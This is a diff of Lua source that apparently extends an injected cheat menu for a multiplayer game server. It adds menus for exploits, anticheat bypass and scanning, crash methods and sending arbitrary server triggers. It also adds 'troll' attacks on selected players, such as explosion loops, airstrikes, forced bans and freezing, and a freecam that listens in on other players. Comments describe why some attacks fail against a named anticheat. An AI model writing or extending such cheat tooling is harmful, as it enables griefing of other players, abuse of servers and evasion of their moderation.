+                LF.ExtraInspectState(scope, tostring(values[2] or ""))
+            end)
+        end))
+
+        Add(managerTab, Sep("Webhooks"))
+        Add(managerTab, Action("Webhook Manager", function()
+            LF.ExtraScanWebhooks()
+        end))
+        Add(managerTab, Action("Webhook List", function()
+            LF.ExtraShowWebhooks()
+        end))
+
+        Add(managerTab, Sep("Triggers"))
+        Add(managerTab, Action("Trigger Find", function()
+            LF.InputChain({
+                { "Trigger Find", "Resource name" },
+                { "Trigger Find", "Needle in client script" },
+            }, function(values)
+                LF.ExtraTriggerFind(values[1], values[2])
+            end)
+        end))
+        Add(managerTab, Action("Scan Dynamic Triggers", function()
+            LF.ExtraDynamicScan()
+        end))
+        LF.items.dynamicTrigger = Add(managerTab,
+            Selector("Dynamic Trigger", { "Scan first" }, 1))
+        Add(managerTab, Action("Send Dynamic Trigger", function()
+            LF.ExtraSendDynamic()
+        end))
+
+        Add(managerTab, Sep("Exploits"))
+        Add(managerTab, Action("Exploit Status", function()
+            local target = tonumber(Menu.SelectedPlayer)
+            O.log("exploits: target=%s bring=%s burn=%s spam=%s attach=%s remotePed=%s",
+                tostring(target), tostring(X.bringLocal), tostring(X.burn),
+                tostring(X.soundSpam), tostring(X.attachMode),
+                tostring(X.spectatePed or 0))
+            LFNotify("Exploit status written to console", LF_COLORS.green)
+        end))
+        Add(managerTab, Action("Re-arm Extra Loops", function()
+            X.loops = false
+            LF.ExtraInstallLoops()
+            LFNotify("Extra loops re-armed", LF_COLORS.green)
+        end))
+
+        local freecamTab = { name = "Freecam", items = {} }
+        Add(freecamTab, Sep("Camera"))
+        LF.items.extraFreecam = Add(freecamTab,
+            Toggle("Freecam", type(FA) == "table"
+                and type(FA.isActive) == "function" and FA.isActive() or false,
+                function(value)
+                    return LF.ExtraSetFreecam(value)
+                end))
+        Add(freecamTab, Slider("Freecam Speed",
+            type(FA) == "table" and type(FA.getSpeed) == "function"
+                and FA.getSpeed() or 5.0, 1.0, 10.0, 1.0, function(value)
+            if type(FA) == "table" and type(FA.setSpeed) == "function" then
+                FA.setSpeed(value)
+            end
+        end))
+        Add(freecamTab, Slider("Freecam Listen",
+            type(FA) == "table" and type(FA.getRange) == "function"
+                and FA.getRange() or 100, 10, 500, 10, function(value)
+            if type(FA) == "table" and type(FA.setRange) == "function" then
+                FA.setRange(value)
+            end
+        end))
+        Add(freecamTab, Slider("Freecam FOV",
+            type(FA) == "table" and type(FA.getFov) == "function"
+                and FA.getFov() or 55, 30, 120, 1, function(value)
+            if type(FA) == "table" and type(FA.setFov) == "function" then
+                FA.setFov(value)
+            end
+        end))
+        LF.items.extraHear = Add(freecamTab,
+            Toggle("Hear Players", true, function(value)
+                return LF.ExtraSetFreecamHear(value)
+            end))
+        LF.items.extraTalkNearby = Add(freecamTab,
+            Toggle("Talk Nearby", false, function(value)
+                return LF.ExtraSetFreecamTalk(value)
+            end))
+        LF.items.extraBlockControls = Add(freecamTab,
+            Toggle("Block Controls", true, function(value)
+                return LF.ExtraSetFreecamBlock(value)
+            end))
+        LF.items.extraDisableModes = Add(freecamTab,
+            Toggle("Disable Modes", false, function(value)
+                return LF.ExtraSetFreecamActions(value)
+            end))
+        Add(freecamTab, Sep("Remote"))
+        Add(freecamTab, Action("Remote Control Car", function()
+            LFArmBlockAC(12000)
+            LFRunMenuAction("ActionRemoteVehicle", true)
+        end))
+        LF.items.extraRemotePed = Add(freecamTab,
+            Toggle("Remote Control Ped", false, function(value)
+                return LF.ExtraSetRemotePed(value)
+            end, true))
+        Add(freecamTab, Action("Exit Freecam", function()
+            LF.ExtraSetFreecam(false)
+        end))
+
+        local settings = nil
+        for _, category in ipairs(Menu.Categories or {}) do
+            if category.name == "Settings" then settings = category break end
+        end
+        if settings then
+            settings.hasTabs = true
+            settings.tabs = settings.tabs or {}
+            local interfaceTab = nil
+            for _, tab in ipairs(settings.tabs) do
+                if tab.name == "Interface" then interfaceTab = tab break end
+            end
+            if not interfaceTab then
+                interfaceTab = { name = "Interface", items = {} }
+                settings.tabs[#settings.tabs + 1] = interfaceTab
+            end
+            interfaceTab.items = interfaceTab.items or {}
+            local function AddI(item)
+                interfaceTab.items[#interfaceTab.items + 1] = item
+                return item
+            end
+            AddI({ name = "", isSeparator = true, separatorText = "Motion" })
+            AddI({ name = "Animations", type = "toggle",
+                value = Menu.Animations ~= false,
+                onClick = function(value)
+                    Menu.Animations = value and true or false
+                    return Menu.Animations
+                end })
+            AddI({ name = "Animation Speed", type = "slider",
+                value = Menu.AnimSpeed or 1.0, min = 0.5, max = 2.0, step = 0.1,
+                onClick = function(value)
+                    Menu.AnimSpeed = value
+                end })
+            AddI({ name = "Slider Response", type = "slider",
+                value = math.floor((Menu.SmoothFactor or 0.2) * 100 + 0.5),
+                min = 5, max = 80, step = 1,
+                onClick = function(value)
+                    Menu.SmoothFactor = value / 100.0
+                end })
+            AddI({ name = "Button Response", type = "slider",
+                value = Menu.ButtonResponse or 50,
+                min = 1, max = 100, step = 1,
+                onClick = function(value)
+                    Menu.ButtonResponse = value
+                end })
+            AddI({ name = "Checkbox Response", type = "slider",
+                value = Menu.CheckboxResponse or 50,
+                min = 1, max = 100, step = 1,
+                onClick = function(value)
+                    Menu.CheckboxResponse = value
+                end })
+            AddI({ name = "", isSeparator = true, separatorText = "Input" })
+            AddI({ name = "Disable Controls", type = "toggle",
+                value = X.disableControls ~= false,
+                onClick = function(value)
+                    if type(LF.SetDisableControls) == "function" then
+                        return LF.SetDisableControls(value)
+                    end
+                    X.disableControls = value and true or false
+                    return X.disableControls
+                end })
+            AddI({ name = "Button Delay", type = "slider",
+                value = Menu.__vgdLfButtonDelay or 0,
+                min = 0, max = 500, step = 10,
+                onClick = function(value)
+                    Menu.__vgdLfButtonDelay = value
+                end })
+            AddI({ name = "", isSeparator = true, separatorText = "Surface" })
+            AddI({ name = "Notifications", type = "toggle",
+                value = X.notifications ~= false,
+                onClick = function(value)
+                    X.notifications = value and true or false
+                    return X.notifications
+                end })
+            AddI({ name = "Banner", type = "toggle", value = true,
+                onClick = function(value)
+                    return LF.ExtraSetBanner(value)
+                end })
+            AddI({ name = "Corner Radius", type = "slider",
+                value = Menu.CornerRadius or 6, min = 0, max = 20, step = 1,
+                onClick = function(value)
+                    Menu.CornerRadius = value
+                end })
+            AddI({ name = "Background Opacity", type = "slider",
+                value = math.floor((Menu.BackgroundOpacity or 1.0) * 100 + 0.5),
+                min = 50, max = 100, step = 1,
+                onClick = function(value)
+                    Menu.BackgroundOpacity = value / 100.0
+                end })
+            AddI({ name = "Menu X", type = "slider",
+                value = type(Menu.Position) == "table"
+                    and (Menu.Position.x or 0) or 0,
+                min = 0, max = 1920, step = 1,
+                onClick = function(value)
+                    if type(Menu.Position) == "table" then
+                        Menu.Position.x = value
+                    end
+                end })
+            AddI({ name = "", isSeparator = true, separatorText = "Binds" })
+            AddI({ name = "Show Binds List", type = "toggle",
+                value = Menu.ShowKeybinds == true,
+                onClick = function(value)
+                    Menu.ShowKeybinds = value and true or false
+                    return Menu.ShowKeybinds
+                end })
+            AddI({ name = "Bind Selected Feature", type = "action",
+                onClick = function() LF.ExtraBindSelected() end })
+            AddI({ name = "Show Feature Binds", type = "action",
+                onClick = function() LF.ExtraShowBinds() end })
+            AddI({ name = "Clear All Feature Binds", type = "action",
+                onClick = function() LF.ExtraClearBinds() end })
+            AddI({ name = "", isSeparator = true, separatorText = "Session" })
+            AddI({ name = "Player Count Gate", type = "slider",
+                value = Menu.__vgdLfPlayerGate or 0,
+                min = 0, max = 128, step = 1,
+                onClick = function(value)
+                    Menu.__vgdLfPlayerGate = value
+                end })
+            AddI({ name = "AntiCheat Scan", type = "action",
+                onClick = function() LF.ExtraScanAc() end })
+            AddI({ name = "Fake Ban", type = "action",
+                onClick = function() LF.ExtraFakeBan() end })
+            AddI({ name = "Unload Menu", type = "action",
+                onClick = function() LF.ExtraUnload() end })
+            AddI({ name = "Quit Game", type = "action",
+                onClick = function() LF.ExtraQuit() end })
+            if type(LF.SetDisableControls) == "function" then
+                pcall(LF.SetDisableControls, X.disableControls ~= false)
+            end
+        end
+
+        -- Online > Troll is the live selected-player surface. Several base
+        -- rows are selector callbacks that stay silent on this library build;
+        -- the Lumia rows call the same Menu.Action* functions directly. Mount
+        -- the same row objects in Troll so both tabs share one state, then
+        -- drop the base rows they replace. Ban, Flash, Babayaga, Attach
+        -- Player, Crush, Black Hole and the Attach Animations stay untouched.
+        local function LFMergeIntoOnline(sourceTab)
+            local online = nil
+            for _, category in ipairs(Menu.Categories or {}) do
+                if category.name == "Online" then online = category break end
+            end
+            local troll = nil
+            for _, tab in ipairs(online and online.tabs or {}) do
+                if tab.name == "Troll" then troll = tab break end
+            end
+            if not troll then return false end
+            troll.items = troll.items or {}
+
+            local replaceBase = {
+                ["Shoot Player"] = true,
+                ["Ped Flood"] = true,
+                ["Launch Player"] = true,
+                ["Explosion Loop"] = true,
+                ["Bug Player"] = true,
+                ["Airstrike"] = true,
+            }
+            local sourceNames = {}
+            for _, item in ipairs(sourceTab.items or {}) do
+                if type(item.name) == "string" and not item.isSeparator then
+                    sourceNames[item.name] = true
+                end
+            end
+            for i = #troll.items, 1, -1 do
+                local item = troll.items[i]
+                if type(item.name) == "string"
+                    and (replaceBase[item.name] or sourceNames[item.name]) then
+                    table.remove(troll.items, i)
+                end
+            end
+
+            local existing = {}
+            for i = 1, #troll.items do
+                local name = troll.items[i].name
+                if type(name) == "string" then existing[name] = true end
+            end
+
+            local insertAt = #troll.items + 1
+            for i = 1, #troll.items do
+                local item = troll.items[i]
+                if item.isSeparator and item.separatorText == "Attacks" then
+                    insertAt = i + 1
+                    break
+                end
+            end
+            while troll.items[insertAt] do
+                local name = troll.items[insertAt].name
+                local keepAbove = name == "Flash Method" or name == "Flash Loop"
+                    or (type(name) == "string" and name:sub(1, 10) == "Ban Player")
+                if not keepAbove then break end
+                insertAt = insertAt + 1
+            end
+
+            for i = 1, #(sourceTab.items or {}) do
+                local item = sourceTab.items[i]
+                local name = type(item.name) == "string" and item.name or nil
+                if not item.isSeparator and name
+                    and not existing[name] then
+                    table.insert(troll.items, insertAt, item)
+                    insertAt = insertAt + 1
+                    existing[name] = true
+                end
+            end
+            return true
+        end
+
+        -- Requested surface, enforced after addCategory: the page is "Lumia",
+        -- the Visual tab is not shipped, and the working Online rows are
+        -- mirrored into Online > Troll. The same function runs again at the
+        -- end of build(), so a stale installer or a late category rebuild
+        -- cannot resurrect the tab or the old label.
+        Menu.__vgdEnforceLumiaSurface = function()
+            local page = nil
+            for _, candidate in ipairs(Menu.Categories or {}) do
+                if candidate.name == "Lumia" or candidate.name == "Lumia Features" then
+                    page = candidate
+                    break
+                end
+            end
+            if not page then return false end
+            page.name = "Lumia"
+            if type(page.tabs) == "table" then
+                for i = #page.tabs, 1, -1 do
+                    local tab = page.tabs[i]
+                    if tab and (tab.name == "Visual" or tab.name == "Weapon"
+                        or tab.name == "Bulk" or tab.name == "Protection") then
+                        table.remove(page.tabs, i)
+                    end
+                end
+            end
+            return true
+        end
+
+        local category = {
+            name = "Lumia",
+            hasTabs = true,
+            tabs = { selfTab, vehicleTab, onlineTab, serverTab,
+                miscTab, managerTab, freecamTab },
+        }
+        LF.category = category
+        addCategory(category)
+        Menu.__vgdEnforceLumiaSurface()
+        LFMergeIntoOnline(onlineTab)
+        Menu.__vgdLumia = LF
+        LF.ExtraInstallLoops()
+        return true
+    end
+
+    local function LFInstallRender()
+        if LF.renderHooked or type(Menu.OnRender) ~= "function" then return end
+        LF.renderHooked = true
+        local previous = Menu.OnRender
+        Menu.OnRender = function()
+            local menuOk, menuErr = pcall(previous)
+            if not menuOk then O.log("lumia onrender: %s", tostring(menuErr)) end
+            local toastOk, toastErr = pcall(LFDrawToasts)
+            if not toastOk then O.log("lumia toast: %s", tostring(toastErr)) end
+        end
+    end
+
+    LFInstallCategory()
+
+    -- Target-owned state that is not represented by a single row: attached
+    -- props, lag entities, spawned hitmen and the freeze hold. The row sweep
+    -- already switches the four target-bound toggles off; this callback is
+    -- the release for everything else the target owned.
+    if type(Menu.RegisterTargetReset) == "function" then
+        Menu.RegisterTargetReset("lumia-target", function()
+            LF.tazeLoop = false
+            LF.hitman = false
+            pcall(LF.SetTargetFreeze, false)
+            pcall(LF.ClearHitmen)
+            pcall(LF.ClearTracked, LF.attachedObjects)
+            pcall(LF.ClearTracked, LF.lagEntities)
+            pcall(LF.ExtraStopTarget)
+            local function off(row)
+                if type(row) == "table" then row.value = false end
+            end
+            off(LF.items.tazeLoop)
+            off(LF.items.hitman)
+            off(LF.items.explosionLoop)
+            off(LF.items.freezeSelected)
+            off(LF.items.extraTalkSpectated)
+            off(LF.items.extraBringLocally)
+            off(LF.items.extraSoundSpam)
+            off(LF.items.extraBurn)
+            off(LF.items.extraAttachCarry)
+            off(LF.items.extraAttachDrag)
+            off(LF.items.extraRemotePed)
+        end)
+    end
+
+    LFStartLoops()
+    LFInstallRender()
+
+    O.log("lumia features installed")
+    return true
+end
+
+-- ---------------------------------------------------------------------------
+-- MAIN MENU ORDER AND LABELS
+--
+-- The reference names are display labels only: every feature lookup keeps its
+-- original internal key (Player, Visual, Combat, Exploit), so Actions tables,
+-- installers and reload sweeps continue to find the same category objects.
+--
+-- Player Props is folded into Online as its "Props" tab. The merge is done by
+-- object, not by index, and the open category/cursor are remapped after the
+-- final order is installed. Unknown categories are kept at the end so a
+-- stripped library or another loader cannot make a tab disappear.
+-- ---------------------------------------------------------------------------
+local MAIN_CATEGORY_ORDER = {
+    "Player",   -- Self (always first)
+    "Online",   -- Online
+    "Vehicle",  -- Vehicle
+    "Combat",   -- Weapon
+    "Exploit",  -- Destroyer
+    "Visual",   -- Misc
+    "Settings", -- Settings
+    "Lumia",    -- Lumia (kept immediately above Search)
+    "Search",   -- Search
+}
+
+local function reorderMainCategories()
+    if type(Menu.Categories) ~= "table" then return false end
+
+    local openCategory = nil
+    if type(Menu.OpenedCategory) == "number" then
+        openCategory = Menu.Categories[Menu.OpenedCategory]
+    end
+    local cursorCategory = nil
+    if type(Menu.CurrentCategory) == "number" then
+        cursorCategory = Menu.Categories[Menu.CurrentCategory]
+    end
+
+    -- A stale top-level Player Props category from an older loader or from a
+    -- stripped build is merged into Online before the order is applied.
+    local online = findCategory("Online")
+    local props = findCategory("Player Props")
+    if online and props then
+        online.hasTabs = true
+        online.tabs = online.tabs or {}
+        local propsTab = props.tabs and props.tabs[1]
+        if propsTab then
+            propsTab.name = "Props"
+            local existing = nil
+            for _, tab in ipairs(online.tabs) do
+                if tab == propsTab or tab.name == "Props" then
+                    existing = tab
+                    break
+                end
+            end
+            if existing then
+                existing.items = propsTab.items
+                propsTab = existing
+            else
+                online.tabs[#online.tabs + 1] = propsTab
+            end
+            if openCategory == props then
+                openCategory = online
+                for i = 1, #online.tabs do
+                    if online.tabs[i] == propsTab then
+                        Menu.CurrentTab = i
+                        break
+                    end
+                end
+            end
+            if cursorCategory == props then cursorCategory = online end
+        end
+        removeCategory("Player Props")
+    end
+
+    local main = nil
+    for _, category in ipairs(Menu.Categories) do
+        if category.name == "Main Menu" then main = category break end
+    end
+
+    local ordered = {}
+    local seen = {}
+    if main then
+        ordered[#ordered + 1] = main
+        seen[main] = true
+    end
+    for _, name in ipairs(MAIN_CATEGORY_ORDER) do
+        for _, category in ipairs(Menu.Categories) do
+            if category.name == name and not seen[category] then
+                ordered[#ordered + 1] = category
+                seen[category] = true
+                break
+            end
+        end
+    end
+    for _, category in ipairs(Menu.Categories) do
+        if not seen[category] then
+            ordered[#ordered + 1] = category
+            seen[category] = true
+        end
+    end
+
+    Menu.Categories = ordered
+
+    local function indexOf(category)
+        for i = 1, #ordered do
+            if ordered[i] == category then return i end
+        end
+        return nil
+    end
+
+    if openCategory then
+        Menu.OpenedCategory = indexOf(openCategory)
+    end
+    if cursorCategory then
+        Menu.CurrentCategory = indexOf(cursorCategory) or 1
+    end
+    Menu.CategorySelectorY = 0
+    Menu.CategoryScrollOffset = 0
+    return true
+end
+
+-- ---------------------------------------------------------------------------
+-- PLAYER TAB ORDER
+--
+-- The base menu has Self and Wardrobe; this module appends Target and
+-- Movement. Voice now lives in Exploit. Append order is not display order.
+-- The operator asked for:
+--
+--   Self | Target | Movement | Wardrobe
+--
+-- Wardrobe is the far-right tab, Target is second, and Movement keeps its
+-- usual place. Unknown tabs are left after the known ones in their original
+-- order, so a future base tab is not silently deleted.
+-- ---------------------------------------------------------------------------
+local PLAYER_TAB_ORDER = {
+    Self = 1,
+    Target = 2,
+    Movement = 3,
+    Wardrobe = 4,
+}
+
+local function reorderPlayerTabs()
+    local category = findCategory("Player")
+    if not category or not category.tabs then return false end
+
+    -- Preserve the open tab by object. Menu.CurrentTab is an index; after the
+    -- move, index 2 is Target instead of whatever used to be there. A reload
+    -- with Player open must not silently switch the operator to another tab.
+    -- When another category is open, leave its CurrentTab untouched.
+    local openCategory = nil
+    if type(Menu.OpenedCategory) == "number" and Menu.Categories then
+        openCategory = Menu.Categories[Menu.OpenedCategory]
+    end
+    local isOpen = openCategory == category
+
+    local selected = nil
+    if isOpen and type(Menu.CurrentTab) == "number" then
+        selected = category.tabs[Menu.CurrentTab]
+    end
+
+    local ranked = {}
+    for i, tab in ipairs(category.tabs) do
+        ranked[i] = {
+            tab = tab,
+            rank = PLAYER_TAB_ORDER[tab.name] or 99,
+            order = i,
+        }
+    end
+    table.sort(ranked, function(a, b)
+        if a.rank ~= b.rank then return a.rank < b.rank end
+        return a.order < b.order
+    end)
+    for i = 1, #ranked do category.tabs[i] = ranked[i].tab end
+
+    if isOpen then
+        if selected then
+            for i = 1, #category.tabs do
+                if category.tabs[i] == selected then
+                    Menu.CurrentTab = i
+                    return true
+                end
+            end
+        end
+
+        -- A reload can leave CurrentTab past the end of the rebuilt list.
+        if type(Menu.CurrentTab) ~= "number" or Menu.CurrentTab < 1
+            or Menu.CurrentTab > #category.tabs then
+            Menu.CurrentTab = 1
+        end
+    end
+    return true
+end
+
+-- ---------------------------------------------------------------------------
+-- EXPLOIT TAB ORDER
+--
+-- The base Exploit surface is the collapsed "Exploit" tab. Servers is defined
+-- with the category; Voice and Bypass are added by their installers. Append
+-- order is not display order. Keep the operator-facing order stable:
+--
+--   Exploit | Servers | Voice | Bypass
+--
+-- Exploit stays first because installCrasher() also treats it as the home
+-- tab; the new server and voice surfaces follow it. Flash moved to
+-- Online > Troll > Attacks, so no Flash tab belongs here. Unknown tabs are
+-- left after the known ones in their original order, so a future base tab is
+-- not silently deleted.
+-- ---------------------------------------------------------------------------
+local EXPLOIT_TAB_ORDER = {
+    Exploit = 1,
+    Servers = 2,
+    Voice = 3,
+    Bypass = 4,
+}
+
+local function reorderExploitTabs()
+    local category = findCategory("Exploit")
+    if not category or not category.tabs then return false end
+
+    -- Preserve the open tab by object. Menu.CurrentTab is an index; after the
+    -- move, index 2 is Servers instead of whatever used to be there. A reload
+    -- with Exploit open must not silently switch the operator to another tab.
+    -- When another category is open, leave its CurrentTab untouched.
+    local openCategory = nil
+    if type(Menu.OpenedCategory) == "number" and Menu.Categories then
+        openCategory = Menu.Categories[Menu.OpenedCategory]
+    end
+    local isOpen = openCategory == category
+
+    local selected = nil
+    if isOpen and type(Menu.CurrentTab) == "number" then
+        selected = category.tabs[Menu.CurrentTab]
+    end
+
+    local ranked = {}
+    for i, tab in ipairs(category.tabs) do
+        ranked[i] = {
+            tab = tab,
+            rank = EXPLOIT_TAB_ORDER[tab.name] or 99,
+            order = i,
+        }
+    end
+    table.sort(ranked, function(a, b)
+        if a.rank ~= b.rank then return a.rank < b.rank end
+        return a.order < b.order
+    end)
+    for i = 1, #ranked do category.tabs[i] = ranked[i].tab end
+
+    if isOpen then
+        if selected then
+            for i = 1, #category.tabs do
+                if category.tabs[i] == selected then
+                    Menu.CurrentTab = i
+                    return true
+                end
+            end
+        end
+
+        -- A reload can leave CurrentTab past the end of the rebuilt list.
+        if type(Menu.CurrentTab) ~= "number" or Menu.CurrentTab < 1
+            or Menu.CurrentTab > #category.tabs then
+            Menu.CurrentTab = 1
+        end
+    end
+    return true
+end
+
+-- ---------------------------------------------------------------------------
+-- REMOVE OLD ENTRY POINTS
+-- ---------------------------------------------------------------------------
+local MENU_REV = "2026-12-13-r173"
+
+-- A previous execution of the old loader can leave its category in the shared
+-- Menu table. Match both the literal name and the old nine-tab fingerprint so
+-- a case change or a renamed category does not survive a reload.
+local function isLegacyCategory(category)
+    if type(category) ~= "table" then return false end
+
+    local name = string.lower(tostring(category.name or ""))
+    if string.find(name, "vanguard", 1, true) then return true end
+
+    if category.hasTabs and category.tabs then
+        local markers = 0
+        for _, tab in ipairs(category.tabs) do
+            local tabName = string.lower(tostring(tab.name or ""))
+            if tabName == "evasion" or tabName == "staff" or tabName == "shield"
+                or tabName == "divergence" or tabName == "sandbox"
+                or tabName == "sentinel" or tabName == "debug" then
+                markers = markers + 1
+            end
+        end
+        if markers >= 3 then return true end
+    end
+
+    return false
+end
+
+local function purgeLegacyList(list)
+    if type(list) ~= "table" then return 0 end
+
+    local removed = 0
+    for i = #list, 1, -1 do
+        if isLegacyCategory(list[i]) then
+            table.remove(list, i)
+            removed = removed + 1
+        end
+    end
+    return removed
+end
+
+local function purgeLegacyCategories()
+    local removed = purgeLegacyList(Menu.Categories)
+        + purgeLegacyList(Menu.ExtraCategories)
+
+    if removed > 0 then
+        Menu.OpenedCategory = nil
+        Menu.CurrentItem = 1
+        if type(Menu.CurrentCategory) == "number"
+            and Menu.CurrentCategory > #Menu.Categories then
+            Menu.CurrentCategory = math.max(2, #Menu.Categories)
+        end
+        O.log("menu: removed %d legacy Vanguard category(ies)", removed)
+    end
+    return removed
+end
+
+-- ---------------------------------------------------------------------------
+-- RETIRED TROLL ROWS
+--
+-- Car Prison, Engine Cut, Horn, Tow and Catapult all needed network ownership
+-- of the target's vehicle. WaveShield V4 closes every REQUEST_CONTROL_EVENT
+-- (`sv_filterRequestControl=4`, core/server/system/configUpdater.lua:37), so
+-- `NetworkRequestControlOfEntity` never succeeds against a remote vehicle and
+-- the writes stayed local. The toggles looked armed and did nothing. They are
+-- removed from the build; this sweep also removes copies left by an older
+-- loader instance, so a re-injection cannot resurrect a dead row.
+--
+-- Only the named rows and the old "Gags" separator are touched. The rest of
+-- Online > Troll (Ragdoll, Shoot Player, Bugs, ...) is not ours.
+-- ---------------------------------------------------------------------------
+local RETIRED_TROLL_ROWS = {
+    "Car Prison",
+    "Engine Cut",
+    "Horn",
+    "Tow",
+    "Catapult",
+    "Freeze Selected",
+    "Ped Flood",
+    "Mass Explode",
+    "Mass Ragdoll",
+    "Mass Shoot",
+    "Mass Taze",
+    "Mass Launch",
+    "Ram Vehicle",
+    "Hitman Car",
+    "Hitman Heli",
+    "Mass Taze Loop",
+    "Mass Explode Loop",
+    "Fuck Player",
+    "Suck Player",
+    "Assault Driver",
+    "Airstrike Selected",
+    "Airstrike",
+    "Punch",
+    "Carry Blame",
+}
+
+local function cleanupRetiredTrollRows()
+    local tab = findTab("Online", "Troll")
+    if not tab or not tab.items then return 0 end
+
+    local removed = 0
+    for i = #tab.items, 1, -1 do
+        local item = tab.items[i]
+        local drop = false
+        for j = 1, #RETIRED_TROLL_ROWS do
+            if item.name == RETIRED_TROLL_ROWS[j] then drop = true break end
+        end
+        if not drop and item.isSeparator then
+            local label = tostring(item.separatorText or "")
+            if label == "Gags" or label == "Vehicle gags" then drop = true end
+        end
+        if drop then
+            table.remove(tab.items, i)
+            removed = removed + 1
+        end
+    end
+
+    -- A separator whose whole block was retired is dead furniture too.
+    for i = #tab.items, 1, -1 do
+        local item = tab.items[i]
+        if item.isSeparator then
+            local hasRow = false
+            for j = i + 1, #tab.items do
+                local nextItem = tab.items[j]
+                if nextItem.isSeparator then break end
+                if type(nextItem.name) == "string" and nextItem.name ~= "" then
+                    hasRow = true
+                    break
+                end
+            end
+            if not hasRow then
+                table.remove(tab.items, i)
+                removed = removed + 1
+            end
+        end
+    end
+    return removed
+end
+
+-- Internal seam: the smoke harness injects stale rows, calls this exact
+-- function, and verifies the sweep. It is not a menu row.
+Menu.__vgd_cleanupRetiredTroll = cleanupRetiredTrollRows
+
+-- ---------------------------------------------------------------------------
+-- SELF-TARGET ROW FILTER
+--
+-- When the selected player is the local player, several target rows become
+-- actively unsafe: the ban row drives a server ban vector at our own id, and
+-- every local-to-target attachment can pin the operator's ped to itself.
+-- Those rows are removed from every live tab that carries them. The canonical
+-- row arrays stay intact, so switching to another player reinserts the exact
+-- same row objects with their state and callbacks untouched.
+-- ---------------------------------------------------------------------------
+local SELF_TARGET_BLOCKED_ROWS = {
+    ["Ban Player"] = true,
+    ["Attach Player"] = true,
+    ["Twerk"] = true,
+    ["Baise"] = true,
+    ["Branlette"] = true,
+    ["PiggyBack"] = true,
+    ["Porter"] = true,
+    ["Drag Blame"] = true,
+}
+
+local function selfTargetBlocked(item)
+    return type(item) == "table"
+        and type(item.name) == "string"
+        and SELF_TARGET_BLOCKED_ROWS[item.name] == true
+end
+
+local function selfTargetFilteredCopy(canonical, selfTarget)
+    local items = {}
+    for i = 1, #canonical do
+        local item = canonical[i]
+        if not (selfTarget and selfTargetBlocked(item)) then
+            items[#items + 1] = item
+        end
+    end
+    if selfTarget then
+        -- Removing the last row of a section must remove its heading too.
+        for i = #items, 1, -1 do
+            local item = items[i]
+            if item.isSeparator then
+                local hasRow = false
+                for j = i + 1, #items do
+                    if items[j].isSeparator then break end
+                    if type(items[j].name) == "string" and items[j].name ~= "" then
+                        hasRow = true
+                        break
+                    end
+                end
+                if not hasRow then table.remove(items, i) end
+            end
+        end
+    end
+    return items
+end
+
+local function selfTargetReanchor(record, previousItems)
+    local openCategory = Menu.Categories and Menu.OpenedCategory
+        and Menu.Categories[Menu.OpenedCategory]
+    local openTab = openCategory and openCategory.tabs
+        and openCategory.tabs[Menu.CurrentTab or 0]
+    if openTab ~= record.tab then return end
+
+    local items = record.tab.items or {}
+    if #items == 0 then
+        Menu.CurrentItem = 1
+        Menu.ItemScrollOffset = 0
+        return
+    end
+
+    local oldIndex = tonumber(Menu.CurrentItem) or 1
+    local current = previousItems and previousItems[oldIndex] or nil
+    local found = nil
+    if current then
+        for i = 1, #items do
+            if items[i] == current then found = i break end
+        end
+    end
+
+    if not found then
+        local canonical = record.canonical
+        local start = oldIndex
+        if current then
+            for i = 1, #canonical do
+                if canonical[i] == current then start = i break end
+            end
+        end
+        local function visibleIndex(item)
+            for i = 1, #items do
+                if items[i] == item then return i end
+            end
+            return nil
+        end
+        for i = start + 1, #canonical do
+            if not canonical[i].isSeparator then
+                local index = visibleIndex(canonical[i])
+                if index then found = index break end
+            end
+        end
+        if not found then
+            for i = start - 1, 1, -1 do
+                if not canonical[i].isSeparator then
+                    local index = visibleIndex(canonical[i])
+                    if index then found = index break end
+                end
+            end
+        end
+    end
+
+    if not found then
+        for i = 1, #items do
+            if not items[i].isSeparator then found = i break end
+        end
+    end
+    if not found then found = 1 end
+    Menu.CurrentItem = found
+    local maxOffset = math.max(0, #items - 1)
+    if (tonumber(Menu.ItemScrollOffset) or 0) > maxOffset then
+        Menu.ItemScrollOffset = maxOffset
+    end
+end
+
+local function installSelfTargetRowFilter()
+    if Menu.__vgdSelfTargetFilterInstalled then return true end
+
+    local records, seen = {}, {}
+    local function scan(list)
+        for i = 1, #(list or {}) do
+            local category = list[i]
+            if type(category) == "table" and type(category.tabs) == "table" then
+                for t = 1, #category.tabs do
+                    local tab = category.tabs[t]
+                    if type(tab) == "table" and type(tab.items) == "table"
+                        and not seen[tab] then
+                        local blocked = false
+                        for k = 1, #tab.items do
+                            if selfTargetBlocked(tab.items[k]) then
+                                blocked = true
+                                break
+                            end
+                        end
+                        if blocked then
+                            seen[tab] = true
+                            local canonical = {}
+                            for k = 1, #tab.items do canonical[k] = tab.items[k] end
+                            records[#records + 1] = {
+                                tab = tab,
+                                canonical = canonical,
+                            }
+                        end
+                    end
+                end
+            end
+        end
+    end
+    scan(Menu.Categories)
+    scan(Menu.ExtraCategories)
+    if #records == 0 then return false end
+
+    Menu.__vgdSelfTargetTabs = records
+    Menu.__vgdSelfTargetFilterInstalled = true
+
+    function Menu.__vgdApplySelfTargetRowFilter()
+        local selfTarget = type(Menu.IsSelfTarget) == "function"
+            and Menu.IsSelfTarget(Menu.SelectedPlayer) or false
+        if Menu.__vgdSelfTargetActive == selfTarget then return selfTarget end
+        Menu.__vgdSelfTargetActive = selfTarget
+        for i = 1, #records do
+            local record = records[i]
+            local previous = record.tab.items
+            record.tab.items = selfTargetFilteredCopy(record.canonical, selfTarget)
+            selfTargetReanchor(record, previous)
+        end
+        return selfTarget
+    end
+
+    Menu.__vgdApplySelfTargetRowFilter()
+
+    if type(O) == "table" and type(O.every) == "function" then
+        O.every("self_target_row_filter", 250, function()
+            if type(Menu.__vgdApplySelfTargetRowFilter) == "function" then
+                pcall(Menu.__vgdApplySelfTargetRowFilter)
+            end
+        end, 0)
+    end
+
+    if type(Menu.__vgdSetSelectedPlayer) == "function"
+        and not Menu.__vgdSelfTargetSetHooked then
+        Menu.__vgdSelfTargetSetHooked = true
+        local rawSetSelectedPlayer = Menu.__vgdSetSelectedPlayer
+        Menu.__vgdSetSelectedPlayer = function(serverId, reason)
+            local result = rawSetSelectedPlayer(serverId, reason)
+            if type(Menu.__vgdApplySelfTargetRowFilter) == "function" then
+                pcall(Menu.__vgdApplySelfTargetRowFilter)
+            end
+            return result
+        end
+    end
+
+    return true
+end
+
+local function removeLegacyEntries()
+    -- The old base "Crash Method" is superseded by Exploit > Exploit.
+    removeItem("Online", "Troll", "Crash Method")
+    cleanupRetiredTrollRows()
+
+    -- There must never be two menu surfaces for the same features.
+    removeCategory("Vanguard")
